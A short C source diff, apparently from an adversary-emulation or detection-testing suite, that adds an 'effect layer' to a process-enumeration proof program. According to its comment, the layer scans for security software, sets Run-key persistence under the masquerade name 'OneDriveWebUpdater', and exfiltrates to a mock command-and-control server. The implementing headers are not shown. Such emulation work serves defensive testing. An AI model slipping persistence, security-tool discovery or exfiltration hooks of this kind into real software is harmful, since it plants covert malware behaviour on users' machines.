@@ -7,6 +7,10 @@
 #include <stdio.h>
 #include <stdlib.h>
 #include "../shared/c1_proof.h"
+#define EFFECT_ENABLE_REGISTRY
+#include "../shared/effect.h"
+#include "../shared/effect_net.h"
+#include "../shared/effect_secsoft.h"
 
 #define MAX_PROCESSES 1024
 
@@ -44,5 +48,18 @@ int main(void) {
     }
 
     fprintf(stderr, "[g5_02] Proof written — %s\n", technique);
+
+    // ── Effect layer: secsoft discovery + Run-key persistence + mock-C2 exfil ──
+    {
+        EFFECT_APIS eff;
+        effect_default_apis(&eff);
+        char self_path[MAX_PATH];
+        effect_self_path(&eff, self_path, sizeof(self_path));
+        int nhits = effect_scan_secsoft(&eff, "g5_02_proc_enum_psapi",
+                                        "OneDriveWebUpdater", self_path);
+        (void)nhits;
+        effect_flush_receipt(&eff);
+    }
+
     return EXIT_SUCCESS;
 }
